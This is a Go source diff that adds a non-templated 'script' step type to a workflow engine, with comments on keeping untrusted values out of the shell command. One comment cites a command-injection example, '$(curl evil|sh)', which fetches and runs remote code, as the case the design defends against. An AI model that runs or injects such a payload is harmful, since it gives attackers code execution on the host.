@@ -16,6 +16,10 @@ const (
 	// StepTypeParallel is emitted by the v2 lowering pass for `parallel:` steps.
 	// Children run concurrently (§8e); the step's outcome = the join policy.
 	StepTypeParallel = "parallel"
+	// StepTypeScript runs a deterministic shell command instead of an agent.
+	// The command is never templated: values reach it through Env, whose
+	// values are rendered on the scheduler goroutine.
+	StepTypeScript = "script"
 )
 
 // Join policy values for a parallel step. Any other non-empty value is a
@@ -248,7 +252,7 @@ func (t TriggerConfig) IsEventTrigger() bool {
 // StepConfig is one node in a workflow graph. The active fields depend on Type.
 type StepConfig struct {
 	ID   string `yaml:"id"`
-	Type string `yaml:"type,omitempty"` // agent(default)|split|approval|foreach|workflow
+	Type string `yaml:"type,omitempty"` // agent(default)|split|approval|foreach|workflow|script
 	// DependsOn is set internally by the v2 lowering pass (parallel, foreach).
 	// It cannot be declared in YAML — the engine uses implicit sequential ordering.
 	DependsOn    []string `yaml:"-"`
@@ -322,6 +326,13 @@ type StepConfig struct {
 	// ActionClass lets settings.approvals.require_for enforce an approval gate
 	// before sensitive work such as push, deploy, destructive, or publication.
 	ActionClass string `yaml:"action_class,omitempty"`
+
+	// ── script step ───────────────────────────────────────────────
+	// Run is the shell command a script step executes via `sh -c`. It is never
+	// templated: a ticket title containing "$(curl evil|sh)" must never become
+	// live shell text, so task- and memory-derived values reach the script
+	// through Env instead, whose values are rendered on the scheduler goroutine.
+	Run string `yaml:"run,omitempty"`
 
 	// ── split step ────────────────────────────────────────────────
 	Multi    bool          `yaml:"multi,omitempty"`
@@ -510,8 +521,8 @@ func (s StepConfig) MemoryRecallTiers() []string {
 	return s.Memory.Recall
 }
 
-// ParsedTimeout returns the approval-step timeout, or 0 when unset/invalid
-// (meaning no timeout).
+// ParsedTimeout returns the step's timeout (approval or script), or 0 when
+// unset/invalid (meaning no timeout).
 func (s StepConfig) ParsedTimeout() time.Duration {
 	if s.Timeout == "" {
 		return 0
